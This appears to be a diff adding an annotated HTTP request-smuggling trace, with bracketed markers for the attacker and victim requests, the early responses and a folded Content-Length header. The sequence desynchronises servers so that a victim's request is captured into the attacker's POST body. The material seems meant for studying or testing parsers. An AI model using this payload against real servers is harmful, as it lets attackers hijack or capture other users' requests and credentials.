@@ -1,0 +1,16 @@
+{[!!!attacker!!!]POST /null HTTP/1.1[!!!special file - respond early!!!]
+Content-length:
+ 41[!!!visible - understands header folding!!!]
+
+[!!!early response 1 here!!!][!!!interpret 41 bytes as ignored req body!!!]GET /z HTTP/1.1
+Content-Length: 61
+X: y}{[!!!attacker!!!]GET /y HTTP/1.1
+???: ?????
+
+}[!!!response 2 here!!!]{[!!!attacker!!!]POST /index.asp HTP/1.1
+Content-Length: 201[!!!visible!!!]
+
+Password=zwrt[!!!victim!!!]GET / HTTP/1.1
+???: ?????
+
+}[!!!response 3 here!!!]{
